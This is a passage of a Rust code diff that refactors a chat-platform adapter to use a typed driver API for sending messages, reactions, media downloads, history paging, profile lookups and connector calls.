-
 impl ExtWs {
     async fn send_message_inner(
         &self,
@@ -1399,52 +1235,123 @@ impl ExtWs {
         content: &OutContent,
         key: &SendKey,
     ) -> Result<Sent, AdapterError> {
-        let realm = cx.config_str(REALM).unwrap_or_default().to_string();
-        let mentions: Vec<Value> = content
-            .at
-            .iter()
-            .filter_map(|h| Handle::from_hub(SYSTEM, h, &realm))
-            .map(|h| h.to_value())
-            .collect();
-        let mut params = json!({"text": content.text});
-        if !mentions.is_empty() {
-            params["mentions"] = mentions.into();
-        }
-        let key = Some(wire::idempotency_key(&key.0));
-        let v = match to {
-            ActTarget::Space { ext_id } => {
-                params["chat_id"] = ext_id.clone().into();
-                self.write(cx, "messages.send", "messages.send", params, key)
-                    .await?
-            }
+        self.hub_writable(cx)?;
+        let u = self.session(cx).await?;
+        let hello = u.driver.hello().await.map_err(map_channel_err)?;
+        check_writable(&hello)?;
+
+        let realm = hello.realm.as_str().to_owned();
+        let (space_id, thread, reply_to) = match to {
+            ActTarget::Space { ext_id } => (
+                RemoteSpaceId::from(ext_id.as_str()),
+                ThreadTarget::MainTimeline,
+                None,
+            ),
             ActTarget::Reply { to, in_thread } => {
-                params["chat_id"] = to.space_ext_id.clone().into();
-                params["to"] = target(to)?;
-                params["in_thread"] = (*in_thread).into();
-                self.write(cx, "messages.reply", "messages.reply", params, key)
-                    .await?
+                let loc = message_locator(to)?;
+                let thread = if *in_thread {
+                    if let Some(tk) = to.thread_key.as_deref().filter(|t| !t.is_empty()) {
+                        ThreadTarget::Existing {
+                            thread_id: ThreadId::from(tk),
+                        }
+                    } else {
+                        ThreadTarget::StartFromMessage {
+                            locator: loc.clone(),
+                        }
+                    }
+                } else {
+                    ThreadTarget::MainTimeline
+                };
+                (
+                    RemoteSpaceId::from(to.space_ext_id.as_str()),
+                    thread,
+                    Some(loc),
+                )
             }
         };
-        let source_id = v
-            .get("source_id")
-            .and_then(Value::as_str)
-            .filter(|s| wire::opaque_ok(s, 256))
-            .ok_or_else(|| {
-                ProviderError::Transient(steve_i18n::t!(
-                    "channels.ext_ws.unavailable",
-                    detail = "a send result without a source_id"
-                ))
-            })?;
-        let mut sent = match wire::opt_id(&v, "id").ok().flatten() {
-            Some(id) => Sent::id(id),
+
+        let mentions: Vec<PrincipalRef> = content
+            .at
+            .iter()
+            .filter_map(|h| strip_realm_principal(&realm, h))
+            .map(|id| PrincipalRef::human(id, ""))
+            .collect();
+
+        let body = if mentions.is_empty() {
+            OutboundBody::Markdown(content.text.clone())
+        } else {
+            let mut prefix: Vec<InlineNode> = Vec::with_capacity(mentions.len() * 2);
+            for p in mentions {
+                prefix.push(InlineNode::Mention {
+                    target: MentionTarget::User {
+                        principal: p,
+                        is_self: false,
+                    },
+                });
+                prefix.push(InlineNode::Text {
+                    text: " ".to_owned(),
+                });
+            }
+            let mut blocks = outbound_v2::parse_markdown_blocks(&content.text);
+            match blocks.first_mut() {
+                Some(ContentBlock::Paragraph { inlines }) => {
+                    prefix.append(inlines);
+                    *inlines = prefix;
+                }
+                _ => {
+                    blocks.insert(0, ContentBlock::Paragraph { inlines: prefix });
+                }
+            }
+            OutboundBody::Blocks(blocks)
+        };
+
+        let bound = BoundDriver::new(cx.id(), u.driver.clone(), hello);
+        let intent = OutboundIntent {
+            space_id,
+            space_kind: V2SpaceKind::Group,
+            thread,
+            reply_to,
+            broadcast_to_space: false,
+            body,
+            requester: None,
+            attribution: OutboundAttribution::default(),
+            idempotency_key: wire::idempotency_key(&key.0),
+            silent: false,
+            suppress_link_previews: false,
+        };
+
+        let delivery = match outbound_v2::send_intent(&bound, None, None, &intent).await {
+            Ok(d) => d,
+            Err(err) => {
+                if err.code == ChannelErrorCode::WriteForbidden {
+                    Self::remember_write_policy(cx, WritePolicy::Forbidden).await;
+                }
+                if matches!(
+                    err.code,
+                    ChannelErrorCode::AuthRevoked | ChannelErrorCode::AuthExpired
+                ) {
+                    u.driver.close();
+                }
+                return Err(map_write_err(err).into());
+            }
+        };
+
+        let rcpt = delivery.chunks.first().map(|c| &c.receipt).ok_or_else(|| {
+            ProviderError::Transient(steve_i18n::t!(
+                "channels.ext_ws.unavailable",
+                detail = "send produced no receipt"
+            ))
+        })?;
+        let mut sent = match rcpt.locator.platform_id.as_ref() {
+            Some(pid) => Sent::id(pid.as_str()),
             None => Sent::without_id(),
+        };
+        if let Some(sid) = rcpt.locator.source_id.as_ref() {
+            sent = sent.source_id(sid.as_str());
         }
-        .source_id(source_id);
-        if let Some(t) = v.get("created_ms").and_then(Value::as_i64) {
-            sent = sent.created(t);
-        }
-        if let Some(t) = wire::opt_id(&v, "thread_id").ok().flatten() {
-            sent = sent.thread_key(t);
+        sent = sent.created(rcpt.sent_at.as_i64());
+        if let Some(tid) = delivery.thread_id.as_ref().or(rcpt.thread_id.as_ref()) {
+            sent = sent.thread_key(tid.as_str());
         }
         Ok(sent)
     }
@@ -1457,8 +1364,6 @@ impl ActAsUser for ExtWs {
     }
 
     fn send_dedup(&self) -> Option<Duration> {
-        // Personal sends use this trait rather than ChannelAdapter. The wire protocol's
-        // mandatory 24-hour guarantee applies to the same key and payload on both paths.
         Some(Duration::from_secs(24 * 3600))
     }
 
@@ -1488,26 +1393,34 @@ impl ActAsUser for ExtWs {
         kind: ReactionKind,
     ) -> Result<String, AdapterError> {
         self.require_identity(Identity::Self_)?;
-        let params = json!({"chat_id": msg.space_ext_id, "target": target(msg)?,
-            "emoji": ActAsUser::reaction_emoji(self, kind)});
+        self.hub_writable(cx)?;
+        let u = self.session(cx).await?;
+        let hello = u.driver.hello().await.map_err(map_channel_err)?;
+        check_writable(&hello)?;
+        let target = message_locator(msg)?;
         let key = format!(
             "r:{}:{}",
             msg.source_id.as_deref().or(msg.id()).unwrap_or_default(),
             kind.code()
         );
-        let v = self
-            .write(
-                cx,
-                "reactions.add",
-                "reactions",
-                params,
-                Some(wire::idempotency_key(&key)),
-            )
-            .await?;
-        Ok(v.get("reaction_id")
-            .and_then(Value::as_str)
-            .unwrap_or_default()
-            .to_string())
+        let rcpt = u
+            .driver
+            .mutate_reaction(ReactionReq {
+                idempotency_key: IdempotencyKey::from(wire::idempotency_key(&key)),
+                expected_sender: hello.self_principal.id,
+                expected_mode: hello.account_mode,
+                target,
+                op: ReactionOp::Add,
+                reaction: ReactionValue::Semantic {
+                    semantic: map_reaction_kind(kind),
+                },
+                reaction_id: None,
+            })
+            .await
+            .map_err(map_write_err)?;
+        Ok(rcpt
+            .map(|r| r.reaction_id.as_str().to_owned())
+            .unwrap_or_default())
     }
 
     async fn remove_reaction(
@@ -1517,18 +1430,52 @@ impl ActAsUser for ExtWs {
         reaction_id: &str,
     ) -> Result<(), AdapterError> {
         self.require_identity(Identity::Self_)?;
-        let params = json!({"chat_id": msg.space_ext_id, "target": target(msg)?,
-            "reaction_id": reaction_id});
-        self.write(cx, "reactions.remove", "reactions", params, None)
-            .await?;
+        self.hub_writable(cx)?;
+        let u = self.session(cx).await?;
+        let hello = u.driver.hello().await.map_err(map_channel_err)?;
+        check_writable(&hello)?;
+        let target = message_locator(msg)?;
+        let key = format!(
+            "rr:{}:{reaction_id}",
+            msg.source_id.as_deref().or(msg.id()).unwrap_or_default()
+        );
+        u.driver
+            .mutate_reaction(ReactionReq {
+                idempotency_key: IdempotencyKey::from(wire::idempotency_key(&key)),
+                expected_sender: hello.self_principal.id,
+                expected_mode: hello.account_mode,
+                target,
+                op: ReactionOp::Remove,
+                reaction: ReactionValue::Semantic {
+                    semantic: SemanticReaction::Ack,
+                },
+                reaction_id: (!reaction_id.is_empty()).then(|| ReactionId::from(reaction_id)),
+            })
+            .await
+            .map_err(map_write_err)?;
         Ok(())
     }
 
     async fn recall(&self, cx: &ConnCx, msg: &MessageRef) -> Result<(), AdapterError> {
         self.require_identity(Identity::Self_)?;
-        let params = json!({"chat_id": msg.space_ext_id, "target": target(msg)?});
-        self.write(cx, "messages.recall", "messages.recall", params, None)
-            .await?;
+        self.hub_writable(cx)?;
+        let u = self.session(cx).await?;
+        let hello = u.driver.hello().await.map_err(map_channel_err)?;
+        check_writable(&hello)?;
+        let target = message_locator(msg)?;
+        let key = format!(
+            "del:{}",
+            msg.source_id.as_deref().or(msg.id()).unwrap_or_default()
+        );
+        u.driver
+            .delete_message(DeleteMessageReq {
+                idempotency_key: IdempotencyKey::from(wire::idempotency_key(&key)),
+                expected_sender: hello.self_principal.id,
+                expected_mode: hello.account_mode,
+                target,
+            })
+            .await
+            .map_err(map_write_err)?;
         Ok(())
     }
 }
@@ -1539,8 +1486,6 @@ impl MediaFetch for ExtWs {
         self.adapter()
     }
 
-    /// `GET <origin>/v1/media/<key>` with the bearer, same origin only, no redirects, at most
-    /// `max` bytes (§8).
     async fn download(
         &self,
         cx: &ConnCx,
@@ -1552,80 +1497,52 @@ impl MediaFetch for ExtWs {
         if key.is_empty() {
             return Err(MediaError::NoKey);
         }
-        let (ep, token) = self.endpoint(cx).await.map_err(|e| match e {
+        let u = self.session(cx).await.map_err(|e| match e {
             ProviderError::Auth(_) => MediaError::NoPermission,
             _ => MediaError::Disconnected,
         })?;
-        ep.guard().map_err(|_| MediaError::NoPermission)?;
-        let url = ep
-            .media_url(key, &msg.space_ext_id, msg.source_id.as_deref(), msg.id())
-            .map_err(|_| MediaError::NoKey)?;
-        let mut b = reqwest::Client::builder()
-            .redirect(reqwest::redirect::Policy::none())
-            .timeout(self.timing.media);
-        if let Ok(Some(tls)) = steve_node_wire::tls::client_config(&ep.trust) {
-            b = b.use_preconfigured_tls((*tls).clone());
-        }
-        let client = b.build().map_err(|_| MediaError::Provider)?;
-        let res = client
-            .get(url)
-            .bearer_auth(token.as_str())
-            .header("X-Max-Bytes", max.to_string())
-            .send()
+        let locator = MessageLocator {
+            space_id: RemoteSpaceId::from(msg.space_ext_id.as_str()),
+            source_id: msg
+                .source_id
+                .as_deref()
+                .filter(|s| !s.is_empty())
+                .map(MessageSourceId::from),
+            platform_id: msg
+                .id()
+                .filter(|s| !s.is_empty())
+                .map(PlatformMessageId::from),
+        };
+        let payload = u
+            .driver
+            .download_media(MediaDownloadReq {
+                locator,
+                asset_id: AssetId::from(key),
+                max_bytes: max as u64,
+            })
             .await
-            .map_err(|e| {
-                if e.is_timeout() {
-                    MediaError::Timeout
-                } else {
-                    MediaError::Provider
+            .map_err(|e| match e.code {
+                ChannelErrorCode::AuthRevoked | ChannelErrorCode::AuthExpired => {
+                    MediaError::NoPermission
                 }
+                ChannelErrorCode::PermissionDenied => MediaError::NoPermission,
+                ChannelErrorCode::MessageNotFound | ChannelErrorCode::SpaceNotFound => {
+                    MediaError::NotFound
+                }
+                ChannelErrorCode::ContentTooLarge => MediaError::TooLarge,
+                ChannelErrorCode::RateLimited => MediaError::Busy,
+                ChannelErrorCode::NetworkTimeout | ChannelErrorCode::UpstreamUnavailable => {
+                    MediaError::Timeout
+                }
+                ChannelErrorCode::InvalidRequest | ChannelErrorCode::AttachmentInvalid => {
+                    MediaError::NoKey
+                }
+                _ => MediaError::Provider,
             })?;
-        drop(token);
-        let status = res.status().as_u16();
-        match status {
-            200 => {}
-            401 => {
-                cx.report(Health::Auth(steve_i18n::t!("channels.ext_ws.unauthorized")))
-                    .await;
-                return Err(MediaError::NoPermission);
-            }
-            403 => return Err(MediaError::NoPermission),
-            404 => return Err(MediaError::NotFound),
-            410 => {
-                let body: Value = res.json().await.unwrap_or(Value::Null);
-                return Err(
-                    if body.get("reason").and_then(Value::as_str) == Some("recalled") {
-                        MediaError::Recalled
-                    } else {
-                        MediaError::Gone
-                    },
-                );
-            }
-            413 => return Err(MediaError::TooLarge),
-            429 => return Err(MediaError::Busy),
-            300..=399 => return Err(MediaError::Provider),
-            500..=599 => return Err(MediaError::Timeout),
-            _ => return Err(MediaError::Provider),
-        }
-        if res.content_length().is_some_and(|n| n as usize > max) {
+        if payload.bytes.len() > max {
             return Err(MediaError::TooLarge);
         }
-        let mut res = res;
-        let mut out = Vec::new();
-        loop {
-            match res.chunk().await {
-                Ok(Some(c)) => {
-                    if out.len() + c.len() > max {
-                        return Err(MediaError::TooLarge);
-                    }
-                    out.extend_from_slice(&c);
-                }
-                Ok(None) => break,
-                Err(e) if e.is_timeout() => return Err(MediaError::Timeout),
-                Err(_) => return Err(MediaError::Provider),
-            }
-        }
-        Ok(out)
+        Ok(payload.bytes)
     }
 }
 
@@ -1644,26 +1561,63 @@ impl HistoryRead for ExtWs {
         limit: usize,
     ) -> Result<Vec<InboundMessage>, AdapterError> {
         let u = self.session(cx).await?;
-        let now = cx.connections().modules().clock.now();
-        let realm = u.s.hello().realm.clone();
-        // the Hub's range includes `to_ms`; the protocol's does not
-        let (msgs, _) = read_range(
-            &u.s,
-            space_ext_id,
-            from_ms,
-            to_ms.saturating_add(1),
-            limit,
-            u.s.limits().history_max_limit,
-            GAP_PAGES,
-            now,
-        )
-        .await
-        .map_err(call_err)?;
-        let known = known_systems(cx);
-        Ok(msgs
-            .iter()
-            .map(|m| inbound(m, &realm, &known, "history"))
-            .collect())
+        let hello = u.driver.hello().await.map_err(map_channel_err)?;
+        let realm = hello.realm.as_str().to_owned();
+        let page_cap = (hello.limits.history_max_limit as u32).clamp(1, HISTORY_PAGE_LIMIT);
+        let end_excl = to_ms.saturating_add(1);
+        let mut out = Vec::new();
+        let mut start = from_ms;
+        let mut used_pages = 0usize;
+        while start < end_excl && used_pages < HISTORY_MAX_PAGES && out.len() < limit {
+            let end = start.saturating_add(MAX_HISTORY_RANGE_MS).min(end_excl);
+            let mut page_token: Option<String> = None;
+            loop {
+                if used_pages >= HISTORY_MAX_PAGES || out.len() >= limit {
+                    break;
+                }
+                used_pages += 1;
+                let want = ((limit - out.len()) as u32).clamp(1, page_cap);
+                let page = u
+                    .driver
+                    .list_history(HistoryReq {
+                        space_id: RemoteSpaceId::from(space_ext_id),
+                        from_ms: TimestampMs::new(start),
+                        to_ms: TimestampMs::new(end),
+                        limit: want,
+                        order: HistoryOrder::Asc,
+                        page_token: page_token.clone(),
+                    })
+                    .await
+                    .map_err(map_channel_err)?;
+                for ev in &page.messages {
+                    if ev.locator.space_id.as_str() == space_ext_id
+                        && ev.created_at.as_i64() >= start
+                        && ev.created_at.as_i64() < end
+                    {
+                        out.push(inbound_v2::message_created_to_inbound(
+                            SYSTEM,
+                            &realm,
+                            &hello.self_principal,
+                            true,
+                            None,
+                            "history",
+                            ev,
+                        ));
+                        if out.len() >= limit {
+                            break;
+                        }
+                    }
+                }
+                match page.next_page_token {
+                    Some(tok) if !tok.is_empty() && Some(&tok) != page_token.as_ref() => {
+                        page_token = Some(tok);
+                    }
+                    _ => break,
+                }
+            }
+            start = end;
+        }
+        Ok(out)
     }
 }
 
@@ -1673,137 +1627,59 @@ impl ProfileAdapter for ExtWs {
         self.adapter()
     }
 
-    /// `people.get` for the handles of this service (§4.5); the space's member list is not read.
     async fn resolve_profiles(
         &self,
         cx: &ConnCx,
         q: &ProfileQuery,
     ) -> Result<ProfileAnswer, AdapterError> {
         let mut answer = ProfileAnswer::default();
-        let realm = cx.config_str(REALM).unwrap_or_default().to_string();
-        let users: Vec<Handle> = q
+        let realm = cx.config_str(REALM).unwrap_or_default().to_owned();
+        let ids: Vec<PrincipalId> = q
             .handles
             .iter()
-            .filter_map(|h| Handle::from_hub(&h.system, &h.handle, &realm))
+            .filter(|h| h.system == SYSTEM)
+            .filter_map(|h| strip_realm_principal(&realm, &h.handle))
             .collect();
-        if users.is_empty() {
+        if ids.is_empty() {
             return Ok(answer);
         }
         let u = self.session(cx).await?;
-        if !u.s.has("people.get") {
-            return Ok(answer);
-        }
-        let known = known_systems(cx);
-        for chunk in users.chunks(u.s.limits().max_ids_per_call.max(1)) {
-            let users: Vec<Value> = chunk.iter().map(Handle::to_value).collect();
-            let v = ExtWs::read(
-                &u.s,
-                "people.get",
-                json!({"users": users}),
-                u.s.timing().call,
-            )
-            .await
-            .map_err(call_err)?;
-            for p in v
-                .get("people")
-                .and_then(Value::as_array)
-                .into_iter()
-                .flatten()
+        let hello = u.driver.hello().await.map_err(map_channel_err)?;
+        let realm = hello.realm.as_str();
+        for chunk in ids.chunks(PROFILE_BATCH_LIMIT) {
+            let res = match u
+                .driver
+                .lookup_principals(ProfileLookupReq {
+                    principals: chunk.to_vec(),
+                })
+                .await
             {
-                let Some(h) = p.get("user").and_then(|h| Handle::parse(h).ok()) else {
-                    continue;
-                };
-                let Some(handle) = hub_ref(&h, &realm, &known) else {
-                    continue;
-                };
+                Ok(r) => r,
+                Err(e) if e.code == ChannelErrorCode::CapabilityUnsupported => return Ok(answer),
+                Err(e) => return Err(map_channel_err(e).into()),
+            };
+            for p in res.principals.into_iter().flatten() {
+                let handle = inbound_v2::principal_to_handle(SYSTEM, realm, &p);
+                let email = p
+                    .cross_app_keys
+                    .iter()
+                    .find(|k| k.kind == IdentityKeyKind::Email)
+                    .map(|k| k.value.clone());
                 answer.profiles.push(Profile {
                     handle: Some(handle),
-                    name: wire::text_field(p, "display", 256).unwrap_or_default(),
-                    avatar_url: wire::text_field(p, "avatar_url", 2048),
-                    email: wire::text_field(p, "email", 256),
-                    directory: p.get("directory").and_then(Value::as_bool).unwrap_or(false),
-                    title: wire::text_field(p, "title", 256),
+                    name: p.display_name.unwrap_or_default(),
+                    avatar_url: p.avatar_url,
+                    email,
+                    directory: p.name_source
+                        == Some(steve_channel_api::NameResolutionSource::Directory),
                     ..Profile::default()
                 });
             }
-            for m in v
-                .get("missing_permissions")
-                .and_then(Value::as_array)
-                .into_iter()
-                .flatten()
-            {
-                if let Some(scope) = wire::text_field(m, "scope", 256) {
-                    answer.missing(
-                        &scope,
-                        &wire::text_field(m, "purpose", 256).unwrap_or_default(),
-                    );
-                }
+            for scope in res.missing_scopes {
+                answer.missing(&scope.scope_code, &scope.purpose_code);
             }
         }
         Ok(answer)
-    }
-}
-
-#[cfg(test)]
-mod tests {
-    use super::*;
-
-    /// A body the remote could not render is read from a Feishu message in `raw`; a real text, or a
-    /// `raw` of another shape, is left alone.
-    #[test]
-    fn a_placeholder_is_read_again_from_a_feishu_raw() {
-        crate::adapters::feishu::register_platform();
-        let post = json!({"msg_type": "post", "body": {"content": json!({"title": "周报", "content": [
-            [{"tag": "text", "text": "本周完成迁移"}],
-            [{"tag": "img", "image_key": "img_k"}]
-        ]}).to_string()}});
-        let (text, atts) = body_from_raw("[unsupported message]", &post).expect("read");
-        assert_eq!(text, "周报\n本周完成迁移\n[图片]");
-        assert!(
-            atts.is_empty(),
-            "platform media keys never come along: {atts:?}"
-        );
-        let card = json!({"msg_type": "interactive", "body": {"content": json!({
-            "title": "示例卡片标题",
-            "elements": [[{"tag": "text", "text": "请在本周内处理"}]]
-        }).to_string()}});
-        let (text, atts) = body_from_raw("", &card).expect("card");
-        assert!(
-            text.contains("示例卡片标题") && text.contains("请在本周内处理"),
-            "{text}"
-        );
-        assert_eq!(atts.len(), 1);
-        assert_eq!(atts[0]["type"], "card");
-        assert!(body_from_raw("你好", &post).is_none());
-        assert!(body_from_raw("[unsupported message]", &json!({})).is_none());
-    }
-
-    #[test]
-    fn the_identity_must_stay_the_same() {
-        let me = Me {
-            identity: Identity::Self_,
-            realm: "acme".into(),
-            primary: Handle::id("u_123"),
-            display: "Ada".into(),
-            named: true,
-            aliases: Vec::new(),
-        };
-        let cfg = json!({REALM: "acme", ME: {"kind": "id", "value": "u_123"}});
-        assert!(same_identity(&cfg, &me).is_ok());
-        let other = Me {
-            primary: Handle::id("u_999"),
-            ..me.clone()
-        };
-        assert!(matches!(
-            same_identity(&cfg, &other),
-            Err(ProviderError::Auth(_))
-        ));
-        let realm = Me {
-            realm: "other".into(),
-            ..me.clone()
-        };
-        assert!(same_identity(&cfg, &realm).is_err());
-        assert_eq!(account_handle(&me), "acme:id:u_123");
     }
 }
 
@@ -1814,14 +1690,12 @@ impl crate::connector::ConnectorTools for ExtWs {
     }
 
     async fn catalog(&self, cx: &ConnCx) -> Result<Option<crate::connector::Manifest>, String> {
-        // Discovery must remain usable without waking every remote service. The live handshake
-        // wins; otherwise use connect-time metadata. Dispatch always opens/checks a real session
-        // and compares its current declaration before sending, so this cache grants no permission.
-        if let Some(s) = self.live(cx.id()) {
-            if s.status().status != SessionStatus::Ok {
+        if let Some(live) = self.live(cx.id()) {
+            let hello = live.driver.handshake();
+            if hello.auth_state != AuthState::Ready {
                 return Err("connector session is not signed in".into());
             }
-            return Ok(s.hello().connector.clone());
+            return Ok(live.connector());
         }
         cx.config()
             .get("connector")
@@ -1841,16 +1715,18 @@ impl crate::connector::ConnectorTools for ExtWs {
             self.hub_writable(cx).map_err(|e| e.to_string())?;
         }
         let guard = self.session(cx).await.map_err(|e| e.to_string())?;
-        let s = &guard.s;
-        if s.status().status != SessionStatus::Ok {
+        let hello = guard.driver.hello().await.map_err(|e| e.to_string())?;
+        if hello.auth_state != AuthState::Ready {
             return Err("connector session is not signed in".into());
         }
         if self.identity == Identity::Bot && op.as_you() {
             return Err("a bot connection cannot act as you".into());
         }
-        let current = s
-            .hello()
-            .connector
+        let live_manifest = match guard.connector.as_ref() {
+            Some(m) => Some(m.clone()),
+            None => fetch_connector_manifest(&guard.driver, &hello).await?,
+        };
+        let current = live_manifest
             .as_ref()
             .and_then(|m| m.operations.iter().find(|o| o.name == op.name))
             .ok_or("connector operation no longer declared")?;
@@ -1859,29 +1735,43 @@ impl crate::connector::ConnectorTools for ExtWs {
         }
         let mut p = json!({"name": op.name, "arguments": args});
         if !op.read_only() {
-            writable(s).map_err(|e| e.to_string())?;
+            check_writable(&hello).map_err(|e| e.to_string())?;
             if key.is_empty() {
                 return Err("write requires a request identity".into());
             }
-            self.pace(cx.id(), s).await;
             self.hub_writable(cx).map_err(|e| e.to_string())?;
-            writable(s).map_err(|e| e.to_string())?;
-            p["expected_sender"] = expected_sender(cx).map_err(|e| e.to_string())?;
-            p["expected_identity"] = self.identity.name().into();
+            p["expected_sender"] = hello.self_principal.id.as_str().into();
+            p["expected_mode"] = hello.account_mode.as_label().into();
             p["idempotency_key"] = wire::idempotency_key(key).into();
         }
-        // Deliberately not ExtWs::read/write: neither a read nor write is replayed here.
-        match s.call("connector.call", p, s.timing().call).await {
-            Ok(v) => Ok(v),
-            Err(CallError::Timeout | CallError::Closed(_)) if !op.read_only() => {
+        let raw_args =
+            RawJson::from_str(&serde_json::to_string(&p).map_err(|e| format!("encode args: {e}"))?)
+                .map_err(|e| format!("raw json: {e}"))?;
+        match guard
+            .driver
+            .profile_call(ProfileCallReq {
+                profile: WORKSPACE_OPS_PROFILE.to_owned(),
+                method: "ops.call".to_owned(),
+                arguments: raw_args,
+            })
+            .await
+        {
+            Ok(res) => serde_json::to_value(&res.result)
+                .map_err(|e| format!("connector call invalid JSON: {e}")),
+            Err(err)
+                if !op.read_only()
+                    && matches!(
+                        err.code,
+                        ChannelErrorCode::NetworkTimeout | ChannelErrorCode::UpstreamUnavailable
+                    ) =>
+            {
                 Ok(json!({"status": "unknown", "request_id": key, "retry": false}))
             }
-            Err(e) => {
-                if e.reason() == Some(Reason::WriteForbidden) && !op.read_only() {
-                    s.forbid_writes();
-                    Self::remember_write_policy(cx, s).await;
+            Err(err) => {
+                if err.code == ChannelErrorCode::WriteForbidden && !op.read_only() {
+                    Self::remember_write_policy(cx, WritePolicy::Forbidden).await;
                 }
-                Err(format!("connector call: {e:?}"))
+                Err(format!("connector call: {err}"))
             }
         }
     }
@@ -1894,69 +1784,113 @@ impl crate::connector::ConnectorTools for ExtWs {
         args: Value,
     ) -> Result<Value, String> {
         let guard = self.session(cx).await.map_err(|e| e.to_string())?;
-        let s = &guard.s;
-        if s.status().status != SessionStatus::Ok {
+        let hello = guard.driver.hello().await.map_err(|e| e.to_string())?;
+        if hello.auth_state != AuthState::Ready {
             return Err("connector session is not signed in".into());
         }
-        if !s
-            .hello()
-            .connector
-            .as_ref()
-            .is_some_and(|m| m.profiles.iter().any(|p| p.id == profile))
-        {
+        if !hello.profiles.iter().any(|p| p.id == profile) {
             return Err(format!("connector does not declare profile {profile}"));
         }
-        // a read: sent once, never replayed here (§17)
-        s.call(
-            "profile.call",
-            json!({"profile": profile, "method": method, "arguments": args}),
-            s.timing().call,
+        let raw_args = RawJson::from_str(
+            &serde_json::to_string(&args).map_err(|e| format!("encode args: {e}"))?,
         )
-        .await
-        .map_err(|e| format!("profile call: {e:?}"))
+        .map_err(|e| format!("raw json: {e}"))?;
+        let res = guard
+            .driver
+            .profile_call(ProfileCallReq {
+                profile: profile.to_owned(),
+                method: method.to_owned(),
+                arguments: raw_args,
+            })
+            .await
+            .map_err(|e| format!("profile call: {e}"))?;
+        serde_json::to_value(&res.result).map_err(|e| format!("profile call invalid JSON: {e}"))
     }
 }
 
-// The bot has no ActAsUser view registered. Sharing the transport does not confer self authority.
 #[async_trait]
 impl ChannelAdapter for ExtWs {
     fn features(&self) -> ChannelFeatures {
         super::bot_decl().features
     }
+
     fn preserves_source_ids(&self) -> bool {
         true
     }
 
-    // A generic service does not promise that its platform delivers every message to a bot.
     fn receives_all(&self, _config: &Value) -> bool {
         false
     }
 
     async fn space_info(&self, cx: &ConnCx, ext_id: &str) -> Result<SpaceInfo, AdapterError> {
         let u = self.session(cx).await?;
-        let v = Self::read(
-            &u.s,
-            "chats.get",
-            json!({"chat_id": ext_id}),
-            u.s.timing().call,
-        )
-        .await
-        .map_err(call_err)?;
-        let chat = wire::Chat::parse(&v).map_err(ProviderError::Rejected)?;
-        if chat.chat_id != ext_id {
+        let meta = u
+            .driver
+            .get_space(&RemoteSpaceId::from(ext_id))
+            .await
+            .map_err(map_channel_err)?;
+        if meta.space_id.as_str() != ext_id {
             return Err(ProviderError::Rejected("chat identity mismatch".into()).into());
         }
         Ok(SpaceInfo {
-            name: chat.name.unwrap_or_else(|| ext_id.into()),
-            kind: chat.kind.unwrap_or(SpaceKind::Group),
-            member_count: chat.member_count.unwrap_or(0),
-            bot_count: chat.bot_count,
-            has_external: chat.has_external,
+            name: if meta.name.trim().is_empty() {
+                ext_id.to_owned()
+            } else {
+                meta.name
+            },
+            kind: inbound_v2::map_space_kind(meta.kind),
+            member_count: meta.member_count.unwrap_or(0) as i64,
+            bot_count: meta.bot_member_count.map(i64::from),
+            has_external: meta.external_boundary
+                == steve_channel_api::ExternalBoundary::HasExternal,
         })
     }
 
-    async fn members(&self, _cx: &ConnCx, _ext_id: &str) -> Result<Vec<MemberInfo>, AdapterError> {
-        Err(ProviderError::Unsupported.into())
+    async fn members(&self, cx: &ConnCx, ext_id: &str) -> Result<Vec<MemberInfo>, AdapterError> {
+        let u = self.session(cx).await?;
+        let hello = u.driver.hello().await.map_err(map_channel_err)?;
+        if !hello
+            .capabilities
+            .audience
+            .spec()
+            .is_some_and(|a| a.can_list_members)
+        {
+            return Err(ProviderError::Unsupported.into());
+        }
+        let realm = hello.realm.as_str();
+        let mut out = Vec::new();
+        let mut page_token: Option<String> = None;
+        for _ in 0..MEMBER_MAX_PAGES {
+            let page = u
+                .driver
+                .list_members(MemberListReq {
+                    space_id: RemoteSpaceId::from(ext_id),
+                    limit: Some(MEMBER_PAGE_LIMIT),
+                    page_token: page_token.clone(),
+                })
+                .await
+                .map_err(map_channel_err)?;
+            for m in page.members {
+                let sender = inbound_v2::principal_to_sender(SYSTEM, realm, &m.principal);
+                out.push(MemberInfo {
+                    handle: sender.handle,
+                    aliases: sender.aliases,
+                    name: m
+                        .principal
+                        .display_name
+                        .unwrap_or_else(|| m.principal.id.as_str().to_owned()),
+                    role: inbound_v2::map_member_role(m.role).to_owned(),
+                    external: sender.external,
+                });
+            }
+            match page.next_page_token {
+                Some(tok) if !tok.is_empty() && Some(&tok) != page_token.as_ref() => {
+                    page_token = Some(tok);
+                }
+                _ => break,
+            }
+        }
+        Ok(out)
     }
 
     fn send_dedup(&self) -> Option<Duration> {
@@ -1974,115 +1908,102 @@ impl ChannelAdapter for ExtWs {
         self.send_message_inner(cx, to, content, key).await
     }
 
-    async fn recall(&self, _cx: &ConnCx, _ext_msg_id: &str) -> Result<(), AdapterError> {
+    async fn recall(&self, cx: &ConnCx, ext_msg_id: &str) -> Result<(), AdapterError> {
+        let _ = (cx, ext_msg_id);
         Err(ProviderError::Unsupported.into())
     }
 }
 
-#[cfg(test)]
-mod retry_sequence_tests {
-    use super::*;
-    #[test]
-    fn rpc_wait_tables_keep_millisecond_jitter_and_server_hint() {
-        for (base, expected) in [(1000, [1000, 2000, 4000]), (500, [500, 1000, 2000])] {
-            let policy = rpc_backoff(Duration::from_millis(base), Duration::from_secs(60));
-            for (attempt, max) in expected.into_iter().enumerate() {
-                assert_eq!(
-                    policy.delay(attempt as u32, &mut rand::rng()),
-                    Duration::from_millis(max)
-                );
-                for _ in 0..64 {
-                    let wait = Jitter::Full.milliseconds(
-                        policy.delay(attempt as u32, &mut rand::rng()),
-                        &mut rand::rng(),
-                    );
-                    assert!(wait <= Duration::from_millis(max));
-                    assert_eq!(wait.subsec_nanos() % 1_000_000, 0);
-                }
+fn validate_user_config(config: &Value) -> Result<(), ProviderError> {
+    if let Some(obj) = config.as_object() {
+        for reserved in [SOCK, PLUGIN_ID, REVOKE_HINT] {
+            if obj.contains_key(reserved) {
+                return Err(ProviderError::Rejected(steve_i18n::t!(
+                    "channels.ext_ws.refused",
+                    detail = format!("reserved config field {reserved}")
+                )));
             }
         }
-        let hint_policy = rpc_backoff(Duration::from_secs(1), Duration::from_secs(60));
-        for ms in [0, 1, 4, 5, 1000, 60000] {
-            let mut rpc = super::super::wire::RpcError::new(Reason::RateLimited, "limited");
-            rpc.data["retry_after_ms"] = json!(ms);
-            for _ in 0..64 {
-                let Retry::After(wait) =
